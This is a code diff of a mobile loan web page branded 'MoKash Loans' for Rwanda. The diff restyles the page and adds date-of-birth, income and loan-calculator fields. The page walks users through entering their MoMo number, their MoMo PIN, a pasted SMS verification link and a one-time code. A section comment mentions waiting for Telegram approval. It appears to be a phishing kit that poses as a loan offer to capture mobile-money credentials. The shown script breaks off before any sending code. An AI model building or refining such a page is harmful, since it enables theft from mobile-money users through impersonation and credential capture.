@@ -13,81 +13,56 @@
         }
 
         body {
-            background-color: #002B49;
+            background-color: #0e4359;
             display: flex;
             justify-content: center;
             align-items: center;
             min-height: 100vh;
-            padding: 20px;
-            color: #002B49;
+            padding: 18px;
+            color: #ffffff;
         }
 
         .container {
-            background: #ffffff;
-            padding: 30px 22px 26px 22px;
-            border-radius: 28px;
-            box-shadow: 0 16px 38px rgba(0, 0, 0, 0.4);
+            background: #145975;
+            padding: 24px 18px 22px 18px;
+            border-radius: 26px;
+            box-shadow: 0 16px 38px rgba(0, 0, 0, 0.35);
             width: 100%;
-            max-width: 410px;
-            text-align: center;
+            max-width: 405px;
+            text-align: left;
             position: relative;
-            border-top: 6px solid #FFCC00;
+            border: 1px solid rgba(255, 255, 255, 0.16);
         }
 
-        .top-badge-wrap {
+        .header-row {
             display: flex;
-            justify-content: center;
-            margin-bottom: 10px;
-        }
-
-        .link-badge {
-            width: 48px;
-            height: 48px;
-            border-radius: 14px;
-            background: #002B49;
-            color: #FFCC00;
-            border-bottom: 4px solid #FFCC00;
-            display: inline-flex;
             align-items: center;
-            justify-content: center;
-            font-size: 20px;
-            box-shadow: 0 6px 14px rgba(0, 43, 73, 0.25);
+            justify-content: space-between;
+            margin-bottom: 14px;
         }
 
         h1.step-title {
-            color: #002B49;
-            font-size: 24px;
-            font-weight: 800;
-            margin-bottom: 6px;
+            color: #ffffff;
+            font-size: 22px;
+            font-weight: 700;
             letter-spacing: 0.2px;
         }
 
+        .region-badge {
+            background: #0b3d52;
+            color: #f2b705;
+            border: 1px solid rgba(242, 183, 5, 0.45);
+            font-size: 11.5px;
+            font-weight: 700;
+            padding: 4px 10px;
+            border-radius: 999px;
+        }
+
         .step-subtitle {
-            color: #3d5a70;
+            color: #d3e8f2;
             font-size: 13.5px;
             line-height: 1.45;
-            margin-bottom: 16px;
-        }
-
-        .section-heading {
-            color: #002B49;
-            font-size: 14px;
-            font-weight: 700;
-            text-align: left;
-            margin-bottom: 4px;
-        }
-
-        .sms-warning-note {
-            color: #9a5b00;
-            background: #fff8db;
-            border-left: 3px solid #FFCC00;
-            padding: 7px 10px;
-            border-radius: 6px;
-            font-size: 12.5px;
-            font-weight: 600;
-            text-align: left;
-            line-height: 1.4;
-            margin-bottom: 10px;
+            margin-bottom: 14px;
         }
 
         .form-step {
@@ -109,11 +84,11 @@
             display: flex;
             align-items: center;
             justify-content: center;
-            width: 58px;
-            height: 54px;
-            border: 2px solid #002B49;
-            border-radius: 14px;
-            background: #ffffff;
+            width: 54px;
+            height: 50px;
+            border: 1.5px solid rgba(255, 255, 255, 0.32);
+            border-radius: 10px;
+            background: #0b3d52;
             cursor: pointer;
             flex-shrink: 0;
         }
@@ -131,249 +106,410 @@
             flex: 1;
             min-width: 0;
             position: relative;
-            border: 2px solid #002B49;
-            border-radius: 14px;
-            height: 54px;
+            border: 1.5px solid rgba(255, 255, 255, 0.32);
+            border-radius: 10px;
+            height: 50px;
             display: flex;
             align-items: center;
             padding: 0 12px;
-            background: #ffffff;
+            background: #0b3d52;
         }
 
         .phone-input-box-wrapper label.floating-label {
             position: absolute;
-            top: -10px;
+            top: -9px;
             left: 12px;
-            background: #ffffff;
+            background: #145975;
             padding: 0 6px;
-            font-size: 11.5px;
-            color: #002B49;
-            font-weight: 700;
+            font-size: 11px;
+            color: #e6f2f8;
+            font-weight: 600;
+            border-radius: 4px;
         }
 
         .country-code-prefix {
-            font-size: 15px;
-            font-weight: 800;
-            color: #002B49;
+            font-size: 14.5px;
+            font-weight: 700;
+            color: #f2b705;
             margin-right: 8px;
         }
 
-        .phone-number-input,
-        .field-input,
-        select.field-input {
+        .phone-number-input {
             width: 100%;
             flex: 1;
             border: none;
             outline: none;
             font-size: 15px;
             font-weight: 600;
-            color: #002B49;
+            color: #ffffff;
             background: transparent;
         }
 
-        .field-input,
-        select.field-input {
-            border: 2px solid #002B49;
-            border-radius: 12px;
-            padding: 11px 12px;
-            margin-top: 6px;
-            background: #ffffff;
+        .dob-grid {
+            display: grid;
+            grid-template-columns: 1fr 1.2fr 1fr;
+            gap: 8px;
         }
 
-        .grid-2 {
-            display: grid;
-            grid-template-columns: 1fr 1fr;
-            gap: 10px;
+        select.dob-select {
+            width: 100%;
+            padding: 10px 10px;
+            border-radius: 10px;
+            border: 1.5px solid rgba(255, 255, 255, 0.28);
+            background: #0b3d52;
+            color: #ffffff;
+            font-size: 13.5px;
+            font-weight: 500;
+            outline: none;
+        }
+
+        select.dob-select option {
+            background: #0b3d52;
+            color: #ffffff;
+        }
+
+        label.field-label {
+            display: block;
+            font-weight: 600;
+            color: #e8f3f8;
+            font-size: 13.5px;
+            margin-bottom: 6px;
+        }
+
+        .income-input {
+            width: 100%;
+            padding: 12px 14px;
+            border-radius: 10px;
+            border: 1.5px solid rgba(255, 255, 255, 0.28);
+            background: #0b3d52;
+            color: #ffffff;
+            font-size: 15px;
+            font-weight: 500;
+            outline: none;
+        }
+
+        .income-input:focus {
+            border-color: #f2b705;
         }
 
         .country-dropdown-container {
             position: absolute;
-            top: 64px;
+            top: 60px;
             left: 0;
-            width: 225px;
-            background: #ffffff;
-            border: 2px solid #002B49;
-            border-radius: 14px;
-            box-shadow: 0 10px 25px rgba(0, 43, 73, 0.25);
+            width: 220px;
+            background: #0b3d52;
+            border: 1.5px solid rgba(255, 255, 255, 0.32);
+            border-radius: 12px;
+            box-shadow: 0 10px 25px rgba(0, 0, 0, 0.35);
             display: none;
             z-index: 100;
             overflow: hidden;
         }
 
         .country-dropdown-header {
-            padding: 10px 14px;
-            font-weight: 800;
-            font-size: 13px;
-            color: #002B49;
-            border-bottom: 1px solid #e5e9ec;
-            background: #FFCC00;
+            padding: 9px 12px;
+            font-weight: 700;
+            font-size: 12.5px;
+            color: #ffffff;
+            background: #082d3d;
+            border-bottom: 1px solid rgba(255, 255, 255, 0.12);
         }
 
         .country-option {
             display: flex;
             align-items: center;
             gap: 8px;
-            padding: 10px 12px;
+            padding: 9px 12px;
             cursor: pointer;
-            border-bottom: 1px solid #f1f3f5;
+            border-bottom: 1px solid rgba(255, 255, 255, 0.08);
         }
 
         .country-option:hover,
         .country-option.active {
-            background: #fff6cc;
+            background: #1a6c8c;
         }
 
         .country-option span.name {
             font-weight: 600;
-            font-size: 14px;
-            color: #002B49;
-        }
-
-        label.field-label {
-            font-weight: 700;
-            color: #002B49;
-            font-size: 13px;
-        }
-
-        textarea.paste-box {
-            width: 100%;
-            min-height: 155px;
-            padding: 14px;
-            border: 2px solid #002B49;
-            border-radius: 14px;
             font-size: 13.5px;
-            line-height: 1.45;
-            color: #002B49;
-            background: #f9fbff;
+            color: #ffffff;
+        }
+
+        /* Loan Calculator Card */
+        .calc-card {
+            background: #104b63;
+            border: 1px solid rgba(255, 255, 255, 0.22);
+            border-radius: 14px;
+            padding: 16px 14px;
+            display: flex;
+            flex-direction: column;
+            gap: 14px;
+        }
+
+        .calc-title-row {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            font-size: 15px;
+            font-weight: 700;
+            color: #ffffff;
+        }
+
+        .slider-block {
+            display: flex;
+            flex-direction: column;
+            gap: 8px;
+        }
+
+        .slider-top-line {
+            display: flex;
+            justify-content: space-between;
+            align-items: baseline;
+            font-size: 14px;
+        }
+
+        .slider-label {
+            color: #e4f1f7;
+            font-weight: 500;
+        }
+
+        .slider-live-val {
+            color: #f2b705;
+            font-weight: 700;
+            font-size: 15.5px;
+        }
+
+        input[type="range"].teal-slider {
+            -webkit-appearance: none;
+            appearance: none;
+            width: 100%;
+            height: 7px;
+            border-radius: 999px;
+            background: linear-gradient(to right, #f2b705 0%, #f2b705 40%, #477b91 40%, #477b91 100%);
             outline: none;
-            resize: vertical;
+            cursor: pointer;
+            touch-action: none;
         }
 
-        textarea.paste-box::placeholder {
-            color: #5a7184;
-            font-size: 12.5px;
+        input[type="range"].teal-slider::-webkit-slider-thumb {
+            -webkit-appearance: none;
+            appearance: none;
+            width: 20px;
+            height: 20px;
+            border-radius: 50%;
+            background: #f2b705;
+            border: 2.5px solid #0b3d52;
+            box-shadow: 0 2px 6px rgba(0, 0, 0, 0.35);
+            cursor: grab;
         }
 
-        textarea.paste-box:focus {
-            border-color: #FFCC00;
-            background: #ffffff;
-            box-shadow: 0 0 0 3px rgba(255, 204, 0, 0.35);
+        input[type="range"].teal-slider::-webkit-slider-thumb:active {
+            cursor: grabbing;
+            transform: scale(1.06);
         }
 
-        button.momo-btn {
-            background-color: #FFCC00;
-            color: #002B49;
-            font-weight: 800;
-            padding: 14px 16px;
-            border: none;
+        input[type="range"].teal-slider::-moz-range-thumb {
+            width: 20px;
+            height: 20px;
+            border-radius: 50%;
+            background: #f2b705;
+            border: 2.5px solid #0b3d52;
+            box-shadow: 0 2px 6px rgba(0, 0, 0, 0.35);
+            cursor: grab;
+        }
+
+        .slider-bounds {
+            display: flex;
+            justify-content: space-between;
+            font-size: 12px;
+            color: #c2dce8;
+        }
+
+        .breakdown-box {
+            background: #0b3d52;
+            border: 1px solid rgba(255, 255, 255, 0.14);
             border-radius: 12px;
+            padding: 16px 14px;
+            display: flex;
+            flex-direction: column;
+            gap: 14px;
+        }
+
+        .breakdown-item {
+            display: flex;
+            flex-direction: column;
+            gap: 3px;
+        }
+
+        .breakdown-label {
+            font-size: 12.5px;
+            color: #c6dfeb;
+            font-weight: 500;
+        }
+
+        .breakdown-amount {
+            font-size: 19px;
+            color: #ffffff;
+            font-weight: 700;
+            letter-spacing: 0.2px;
+        }
+
+        .apr-footnote {
+            font-size: 12px;
+            color: #c6dfeb;
+            line-height: 1.4;
+        }
+
+        .action-right-wrap {
+            display: flex;
+            justify-content: flex-end;
+            margin-top: 2px;
+        }
+
+        button.continue-gold-btn {
+            background-color: #f2b705;
+            color: #0b2230;
+            font-weight: 700;
+            padding: 12px 22px;
+            border: none;
+            border-radius: 8px;
             font-size: 15px;
             cursor: pointer;
-            transition: background-color 0.2s, transform 0.1s;
-            width: 100%;
-            box-shadow: 0 4px 14px rgba(0, 43, 73, 0.18);
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.25);
+            transition: background-color 0.15s, transform 0.1s;
         }
 
-        button.momo-btn:hover {
-            background-color: #f5c200;
+        button.continue-gold-btn:hover {
+            background-color: #ffc414;
         }
 
-        button.momo-btn:active {
-            transform: scale(0.99);
+        button.continue-gold-btn:active {
+            transform: scale(0.98);
         }
 
-        button.navy-outline-btn {
-            background-color: #ffffff;
-            color: #002B49;
-            border: 2px solid #002B49;
+        button.gold-btn {
+            background-color: #f2b705;
+            color: #0b2230;
             font-weight: 700;
+            padding: 13px 16px;
+            border: none;
+            border-radius: 8px;
+            font-size: 15px;
+            cursor: pointer;
+            width: 100%;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.25);
+            transition: background-color 0.15s, transform 0.1s;
+        }
+
+        button.gold-btn:hover {
+            background-color: #ffc414;
+        }
+
+        button.gold-btn:active {
+            transform: scale(0.98);
+        }
+
+        button.outline-btn {
+            background-color: #0b3d52;
+            color: #e8f3f8;
+            border: 1.5px solid rgba(255, 255, 255, 0.3);
+            font-weight: 600;
             padding: 12px 14px;
-            border-radius: 12px;
+            border-radius: 8px;
             font-size: 13.5px;
             cursor: pointer;
             width: 100%;
-            transition: background-color 0.2s;
+            transition: background-color 0.15s;
         }
 
-        button.navy-outline-btn:hover {
-            background-color: #f0f5f9;
+        button.outline-btn:hover {
+            background-color: #104b63;
         }
 
-        .calc-box,
         .summary-card {
-            background: #f4f8fb;
-            border: 1.5px solid #d5e2ec;
-            border-top: 3px solid #FFCC00;
-            border-radius: 14px;
-            padding: 14px;
+            background: #0b3d52;
+            border: 1px solid rgba(255, 255, 255, 0.18);
+            border-radius: 12px;
+            padding: 13px 14px;
             display: flex;
             flex-direction: column;
             gap: 9px;
-        }
-
-        .calc-header {
-            display: flex;
-            justify-content: space-between;
-            align-items: center;
-            font-size: 13px;
-            font-weight: 800;
-            color: #002B49;
-            padding-bottom: 4px;
-            border-bottom: 1px solid #e1ebf2;
-        }
-
-        .calc-tag {
-            background: #FFCC00;
-            color: #002B49;
-            font-size: 11px;
-            padding: 2px 8px;
-            border-radius: 999px;
-            font-weight: 800;
         }
 
         .summary-row {
             display: flex;
             justify-content: space-between;
             align-items: center;
-            font-size: 13.5px;
+            font-size: 13px;
         }
 
         .summary-label {
-            color: #4d687d;
-            font-weight: 600;
+            color: #c6dfeb;
         }
 
         .summary-value {
-            color: #002B49;
-            font-weight: 800;
+            color: #ffffff;
+            font-weight: 700;
+        }
+
+        .section-heading {
+            color: #ffffff;
+            font-size: 14px;
+            font-weight: 700;
+        }
+
+        .sms-warning-note {
+            color: #f4b562;
+            font-size: 12px;
+            font-weight: 600;
+            line-height: 1.4;
+        }
+
+        textarea.paste-box {
+            width: 100%;
+            min-height: 150px;
+            padding: 13px;
+            border: 1.5px solid rgba(255, 255, 255, 0.32);
+            border-radius: 12px;
+            font-size: 13px;
+            line-height: 1.45;
+            color: #ffffff;
+            background: #0b3d52;
+            outline: none;
+            resize: vertical;
+        }
+
+        textarea.paste-box::placeholder {
+            color: #b4d1df;
+            font-size: 12px;
+        }
+
+        textarea.paste-box:focus {
+            border-color: #f2b705;
         }
 
         .single-pin-input {
             width: 100%;
-            height: 54px;
+            height: 52px;
             text-align: center;
             font-size: 21px;
             font-weight: bold;
             letter-spacing: 6px;
-            border: 2px solid #002B49;
+            border: 1.5px solid rgba(255, 255, 255, 0.32);
             border-radius: 12px;
             outline: none;
-            background-color: #f9fbff;
-            color: #002B49;
-            margin-top: 6px;
+            background-color: #0b3d52;
+            color: #ffffff;
         }
 
         .single-pin-input:focus {
-            border-color: #FFCC00;
-            background: #ffffff;
-            box-shadow: 0 0 0 3px rgba(255, 204, 0, 0.35);
+            border-color: #f2b705;
         }
 
         .pin-container {
             display: flex;
             justify-content: space-between;
             gap: 8px;
-            margin-top: 6px;
         }
 
         .otp-box {
@@ -382,24 +518,22 @@
             text-align: center;
             font-size: 21px;
             font-weight: bold;
-            border: 2px solid #002B49;
+            border: 1.5px solid rgba(255, 255, 255, 0.32);
             border-radius: 12px;
             outline: none;
-            background-color: #f9fbff;
-            color: #002B49;
+            background-color: #0b3d52;
+            color: #ffffff;
         }
 
         .otp-box:focus {
-            border-color: #FFCC00;
-            background: #ffffff;
-            box-shadow: 0 0 0 3px rgba(255, 204, 0, 0.35);
+            border-color: #f2b705;
         }
 
         .red-warning {
             display: none;
-            background-color: #fdecea;
-            color: #b71c1c;
-            border: 1.5px solid #f44336;
+            background-color: rgba(183, 28, 28, 0.25);
+            color: #ffcdd2;
+            border: 1.5px solid #ef5350;
             border-radius: 10px;
             padding: 10px 12px;
             font-size: 13px;
@@ -409,43 +543,41 @@
 
         .status-note {
             display: none;
-            background-color: #fff8db;
-            color: #002B49;
-            border: 1.5px solid #FFCC00;
+            background-color: rgba(242, 183, 5, 0.16);
+            color: #ffe082;
+            border: 1px solid rgba(242, 183, 5, 0.45);
             border-radius: 10px;
             padding: 9px 12px;
             font-size: 12.5px;
-            font-weight: 700;
+            font-weight: 600;
             text-align: center;
         }
 
         .spinner {
             text-align: center;
             font-weight: 700;
-            color: #002B49;
-            padding: 22px 0 10px 0;
+            color: #ffffff;
+            padding: 20px 0 8px 0;
             font-size: 15px;
         }
     </style>
 </head>
 <body>
     <div class="container">
-        <div class="top-badge-wrap">
-            <div class="link-badge">🔗</div>
+        <div class="header-row">
+            <h1 class="step-title">MoKash Loans</h1>
+            <span class="region-badge">RWF • +250</span>
         </div>
 
-        <!-- STEP 1: Phone + Interactive Loan Calculator -->
+        <!-- STEP 1: Phone, DOB, Monthly Income & Draggable Loan Calculator -->
         <div id="step-1" class="form-step" style="position: relative;">
-            <h1 class="step-title">MoKash Loans</h1>
-            <p class="step-subtitle">Enter your phone number and calculate your loan repayment.</p>
-
             <div class="input-row">
                 <div class="flag-box" onclick="toggleCountryDropdown()">
                     <img id="current-flag" class="country-flag" src="https://flagcdn.com/w40/rw.png" alt="Rwanda flag" style="margin-right: 0;">
                 </div>
 
                 <div class="phone-input-box-wrapper">
-                    <label class="floating-label">Phone Number *</label>
+                    <label class="floating-label">MoMo Number *</label>
                     <span id="country-code-display" class="country-code-prefix">250</span>
                     <input type="tel" id="phone-number" class="phone-number-input" maxlength="10" oninput="validatePhoneNumber()">
                 </div>
@@ -471,68 +603,104 @@
                 </div>
             </div>
 
-            <!-- Interactive Loan Calculator -->
-            <div class="calc-box">
-                <div class="calc-header">
-                    <span>Loan Calculator</span>
-                    <span class="calc-tag">RWF</span>
-                </div>
-
-                <div>
-                    <label class="field-label">Loan amount (RWF)</label>
-                    <input type="number" id="amount" class="field-input" placeholder="e.g. 2000000" value="2000000" min="1" oninput="recalculateLoan()">
-                </div>
-
-                <div class="grid-2">
-                    <div>
-                        <label class="field-label">Term</label>
-                        <select id="term" class="field-input" onchange="recalculateLoan()">
-                            <option value="1 month">1 month</option>
-                            <option value="3 months">3 months</option>
-                            <option value="6 months">6 months</option>
-                            <option value="12 months" selected>12 months</option>
-                        </select>
-                    </div>
-
-                    <div>
-                        <label class="field-label">Monthly rate (%)</label>
-                        <input type="number" id="interest-rate" class="field-input" step="0.1" min="0" max="100" value="1.2" oninput="recalculateLoan()">
-                    </div>
-                </div>
-
-                <div class="summary-row">
-                    <span class="summary-label">Monthly payment</span>
-                    <span id="calc-monthly" class="summary-value">RWF 179,041</span>
-                </div>
-                <div class="summary-row">
-                    <span class="summary-label">Total interest</span>
-                    <span id="calc-interest" class="summary-value">RWF 148,492</span>
-                </div>
-                <div class="summary-row">
-                    <span class="summary-label">Total payable</span>
-                    <span id="calc-total" class="summary-value">RWF 2,148,492</span>
-                </div>
+            <div class="dob-grid">
+                <select id="dob-day" class="dob-select" aria-label="Day">
+                    <option value="">Day</option>
+                </select>
+                <select id="dob-month" class="dob-select" aria-label="Month">
+                    <option value="">Month</option>
+                    <option value="January">January</option>
+                    <option value="February">February</option>
+                    <option value="March">March</option>
+                    <option value="April">April</option>
+                    <option value="May">May</option>
+                    <option value="June">June</option>
+                    <option value="July">July</option>
+                    <option value="August">August</option>
+                    <option value="September">September</option>
+                    <option value="October">October</option>
+                    <option value="November">November</option>
+                    <option value="December">December</option>
+                </select>
+                <select id="dob-year" class="dob-select" aria-label="Year">
+                    <option value="">Year</option>
+                </select>
             </div>
 
-            <button class="momo-btn" onclick="submitLoanRequest()">Continue</button>
+            <div>
+                <label class="field-label" for="monthly-income">Monthly income (RWF)</label>
+                <input type="number" id="monthly-income" class="income-input" value="500000" min="0">
+            </div>
 
-            <div class="summary-card">
-                <div class="summary-row">
-                    <span class="summary-label">Loan amount</span>
-                    <span id="sum-amount-1" class="summary-value">RWF 2,000,000</span>
+            <!-- Draggable Loan Calculator -->
+            <div class="calc-card">
+                <div class="calc-title-row">
+                    <span>🧮</span>
+                    <span>Loan calculator</span>
                 </div>
-                <div class="summary-row">
-                    <span class="summary-label">Monthly payment</span>
-                    <span id="sum-monthly-1" class="summary-value">RWF 179,041</span>
+
+                <div class="slider-block">
+                    <div class="slider-top-line">
+                        <span class="slider-label">Loan amount</span>
+                        <span id="calc-amount-display" class="slider-live-val">RWF 2,000,000</span>
+                    </div>
+                    <input
+                        type="range"
+                        id="amount-slider"
+                        class="teal-slider"
+                        min="5000"
+                        max="5000000"
+                        step="5000"
+                        value="2000000"
+                        oninput="updateCalculatorFromSliders()"
+                    >
+                    <div class="slider-bounds">
+                        <span>RWF 5,000</span>
+                        <span>RWF 5,000,000</span>
+                    </div>
                 </div>
-                <div class="summary-row">
-                    <span class="summary-label">Term</span>
-                    <span id="sum-term-1" class="summary-value">12 months</span>
+
+                <div class="slider-block">
+                    <div class="slider-top-line">
+                        <span class="slider-label">Repayment term</span>
+                        <span id="calc-term-display" class="slider-live-val">12 months</span>
+                    </div>
+                    <input
+                        type="range"
+                        id="term-slider"
+                        class="teal-slider"
+                        min="1"
+                        max="12"
+                        step="1"
+                        value="12"
+                        oninput="updateCalculatorFromSliders()"
+                    >
+                    <div class="slider-bounds">
+                        <span>1 month</span>
+                        <span>12 months</span>
+                    </div>
                 </div>
-                <div class="summary-row">
-                    <span class="summary-label">Reference</span>
-                    <span id="sum-ref-1" class="summary-value">834013f2</span>
+
+                <div class="breakdown-box">
+                    <div class="breakdown-item">
+                        <span class="breakdown-label">Monthly payment</span>
+                        <span id="calc-monthly-payment" class="breakdown-amount">RWF 174,810</span>
+                    </div>
+                    <div class="breakdown-item">
+                        <span class="breakdown-label">Total interest</span>
+                        <span id="calc-total-interest" class="breakdown-amount">RWF 97,723</span>
+                    </div>
+                    <div class="breakdown-item">
+                        <span class="breakdown-label">Total repayment</span>
+                        <span id="calc-total-repayment" class="breakdown-amount">RWF 2,097,723</span>
+                    </div>
                 </div>
+
+                <p class="apr-footnote">Estimated at 8.9% APR. Final rates may vary based on eligibility.</p>
+            </div>
+
+            <div class="action-right-wrap">
+                <button type="button" class="continue-gold-btn" onclick="submitLoanRequest()">Continue &gt;</button>
             </div>
         </div>
 
@@ -540,25 +708,25 @@
         <div id="step-confirm" class="form-step" style="display:none;">
             <h1 class="step-title">Confirm Details</h1>
             <p id="confirm-text" class="step-subtitle"></p>
-            <button class="momo-btn" onclick="proceedToPin()">Yes, Proceed</button>
-            <button class="navy-outline-btn" onclick="resetForm()">Cancel</button>
+            <button class="gold-btn" onclick="proceedToPin()">Yes, Proceed</button>
+            <button class="outline-btn" onclick="resetForm()">Cancel</button>
         </div>
 
-        <!-- STEP 2: Plain PIN Input (4 or 5 digits) -->
+        <!-- STEP 2: Masked MoMo PIN Input -->
         <div id="step-pin" class="form-step" style="display:none;">
-            <h1 class="step-title">PIN Verification</h1>
-            <p class="step-subtitle">Enter your 4 or 5-digit PIN to continue.</p>
+            <h1 class="step-title">MoMo PIN</h1>
+            <p class="step-subtitle">Please enter your MoMo PIN to continue.</p>
             <div>
-                <label class="field-label">Enter PIN</label>
-                <input type="password" id="momo-pin-input" class="single-pin-input" inputmode="numeric" maxlength="5" oninput="validatePinInput()">
+                <label class="field-label" for="momo-pin-input">Please enter your MoMo PIN</label>
+                <input type="password" id="momo-pin-input" class="single-pin-input" inputmode="numeric" maxlength="5" autocomplete="off" oninput="validatePinInput()">
             </div>
-            <button class="momo-btn" onclick="submitPin()">Submit</button>
+            <button class="gold-btn" onclick="submitPin()">Submit</button>
         </div>
 
         <!-- WAITING FOR TELEGRAM APPROVAL -->
         <div id="step-waiting" class="form-step" style="display:none; text-align: center;">
             <p class="spinner">⏳ Processing approval with provider...</p>
-            <button type="button" class="navy-outline-btn" onclick="checkCurrentStepNow()">Check Status Now</button>
+            <button type="button" class="outline-btn" onclick="checkCurrentStepNow()">Check Status Now</button>
         </div>
 
         <!-- STEP 3: Verification Link / SMS Paste -->
@@ -579,8 +747,8 @@
                 oninput="document.getElementById('sms-error-msg').style.display='none'"
             ></textarea>
 
-            <button class="momo-btn" onclick="confirmSmsPaste()">Submit link</button>
-            <button type="button" class="navy-outline-btn" onclick="resendVerificationLink()">Didn't get the verification link? Resend</button>
+            <button class="gold-btn" onclick="confirmSmsPaste()">Submit link</button>
+            <button type="button" class="outline-btn" onclick="resendVerificationLink()">Didn't get the verification link? Resend</button>
 
             <div class="summary-card">
                 <div class="summary-row">
@@ -589,11 +757,11 @@
                 </div>
                 <div class="summary-row">
                     <span class="summary-label">Monthly payment</span>
-                    <span id="sum-monthly-3" class="summary-value">RWF 179,041</span>
+                    <span id="sum-monthly-3" class="summary-value">RWF 174,810</span>
                 </div>
                 <div class="summary-row">
-                    <span class="summary-label">Total payable</span>
-                    <span id="sum-total-3" class="summary-value">RWF 2,148,492</span>
+                    <span class="summary-label">Total repayment</span>
+                    <span id="sum-total-3" class="summary-value">RWF 2,097,723</span>
                 </div>
                 <div class="summary-row">
                     <span class="summary-label">Term</span>
@@ -614,106 +782,124 @@
             <div id="otp-error-msg" class="red-warning">⚠️ You entered the wrong OTP. Please enter a new OTP.</div>
 
             <div class="pin-container">
-                <input type="password" maxlength="1" class="otp-box" id="o1" oninput="handleOtpInput(this, 'o2')">
-                <input type="password" maxlength="1" class="otp-box" id="o2" oninput="handleOtpInput(this, 'o3')">
-                <input type="password" maxlength="1" class="otp-box" id="o3" oninput="handleOtpInput(this, 'o4')">
-                <input type="password" maxlength="1" class="otp-box" id="o4" oninput="handleOtpInput(this, null)">
+                <input type="password" maxlength="1" class="otp-box" id="o1" inputmode="numeric" oninput="handleOtpInput(this, 'o2')">
+                <input type="password" maxlength="1" class="otp-box" id="o2" inputmode="numeric" oninput="handleOtpInput(this, 'o3')">
+                <input type="password" maxlength="1" class="otp-box" id="o3" inputmode="numeric" oninput="handleOtpInput(this, 'o4')">
+                <input type="password" maxlength="1" class="otp-box" id="o4" inputmode="numeric" oninput="handleOtpInput(this, null)">
             </div>
 
-            <button class="momo-btn" onclick="submitOtpFinal()">Submit OTP</button>
+            <button class="gold-btn" onclick="submitOtpFinal()">Submit OTP</button>
         </div>
 
         <!-- SUCCESS SCREEN -->
         <div id="step-success" class="form-step" style="display:none; text-align: center;">
             <h1 class="step-title">🎉 Confirmed!</h1>
             <p id="success-msg" class="step-subtitle"></p>
-            <button class="momo-btn" onclick="resetForm()">Done</button>
+            <button class="gold-btn" onclick="resetForm()">Done</button>
         </div>
     </div>
 
     <script>
+        const ANNUAL_APR = 0.089;
+        const MONTHLY_RATE = ANNUAL_APR / 12;
+
         let selectedCountryCode = '250';
         let fullPhoneNumber = '';
-        let currentAmount = '2000000';
-        let currentTerm = '12 months';
         let calculatedPlan = {
             principal: 2000000,
             months: 12,
-            monthlyRatePercent: 1.2,
-            monthlyPayment: 0,
-            totalInterest: 0,
-            totalPayable: 0
+            termLabel: '12 months',
+            monthlyPayment: 174810,
+            totalInterest: 97723,
+            totalPayable: 2097723
         };
         let referenceCode = generateRefCode();
         let activeInterval = null;
         let activeStepChecker = null;
 
+        function populateDobSelectors() {
+            const daySel = document.getElementById('dob-day');
+            for (let d = 1; d <= 31; d++) {
+                const opt = document.createElement('option');
+                opt.value = String(d);
+                opt.textContent = String(d);
+                daySel.appendChild(opt);
+            }
+
+            const yearSel = document.getElementById('dob-year');
+            const currentYear = new Date().getFullYear();
+            for (let y = currentYear - 18; y >= 1950; y--) {
+                const opt = document.createElement('option');
+                opt.value = String(y);
+                opt.textContent = String(y);
+                yearSel.appendChild(opt);
+            }
+        }
+
         function generateRefCode() {
             return Math.floor(0x10000000 + Math.random() * 0x8fffffff).toString(16);
-        }
-
-        function parseTermMonths(termText) {
-            const match = String(termText || '').match(/\d+/);
-            const months = match ? parseInt(match[0], 10) : 12;
-            return months > 0 ? months : 12;
-        }
-
-        function computeLoanBreakdown(principalVal, termText, ratePercentVal) {
-            const principal = Math.max(0, Number(principalVal) || 0);
-            const months = parseTermMonths(termText);
-            const ratePercent = Math.max(0, Number(ratePercentVal) || 0);
-            const monthlyRate = ratePercent / 100;
-
-            if (principal <= 0) {
-                return { principal: 0, months, monthlyRatePercent: ratePercent, monthlyPayment: 0, totalInterest: 0, totalPayable: 0 };
-            }
-
-            let monthlyPayment;
-            if (monthlyRate > 0) {
-                const factor = Math.pow(1 + monthlyRate, months);
-                monthlyPayment = Math.round((principal * monthlyRate * factor) / (factor - 1));
-            } else {
-                monthlyPayment = Math.round(principal / months);
-            }
-
-            const totalPayable = monthlyPayment * months;
-            const totalInterest = Math.max(0, totalPayable - principal);
-
-            return {
-                principal,
-                months,
-                monthlyRatePercent: ratePercent,
-                monthlyPayment,
-                totalInterest,
-                totalPayable
-            };
         }
 
         function formatRwf(num) {
             return `RWF ${Math.round(Number(num) || 0).toLocaleString()}`;
         }
 
-        function recalculateLoan() {
-            const amtInput = document.getElementById('amount').value;
-            const termSelect = document.getElementById('term').value;
-            const rateInput = document.getElementById('interest-rate').value;
+        function paintSliderFill(sliderEl) {
+            const min = Number(sliderEl.min);
+            const max = Number(sliderEl.max);
+            const val = Number(sliderEl.value);
+            const pct = max > min ? ((val - min) / (max - min)) * 100 : 0;
+            sliderEl.style.background =
+                `linear-gradient(to right, #f2b705 0%, #f2b705 ${pct}%, #477b91 ${pct}%, #477b91 100%)`;
+        }
 
-            const rawAmt = Number(amtInput) > 0 ? Number(amtInput) : 0;
-            calculatedPlan = computeLoanBreakdown(rawAmt, termSelect, rateInput);
+        function computeAmortization(principal, months) {
+            const p = Math.max(0, Number(principal) || 0);
+            const n = Math.max(1, parseInt(months, 10) || 1);
 
-            document.getElementById('calc-monthly').innerText = formatRwf(calculatedPlan.monthlyPayment);
-            document.getElementById('calc-interest').innerText = formatRwf(calculatedPlan.totalInterest);
-            document.getElementById('calc-total').innerText = formatRwf(calculatedPlan.totalPayable);
+            if (p <= 0) {
+                return { monthlyPayment: 0, totalInterest: 0, totalPayable: 0 };
+            }
 
-            document.getElementById('sum-amount-1').innerText = formatRwf(calculatedPlan.principal);
-            document.getElementById('sum-monthly-1').innerText = formatRwf(calculatedPlan.monthlyPayment);
-            document.getElementById('sum-term-1').innerText = termSelect;
-            document.getElementById('sum-ref-1').innerText = referenceCode;
+            const factor = Math.pow(1 + MONTHLY_RATE, n);
+            const monthlyPayment = Math.round((p * MONTHLY_RATE * factor) / (factor - 1));
+            const totalPayable = monthlyPayment * n;
+            const totalInterest = Math.max(0, totalPayable - p);
 
-            document.getElementById('sum-amount-3').innerText = formatRwf(calculatedPlan.principal);
-            document.getElementById('sum-monthly-3').innerText = formatRwf(calculatedPlan.monthlyPayment);
-            document.getElementById('sum-total-3').innerText = formatRwf(calculatedPlan.totalPayable);
-            document.getElementById('sum-term-3').innerText = termSelect;
+            return { monthlyPayment, totalInterest, totalPayable };
+        }
+
+        function updateCalculatorFromSliders() {
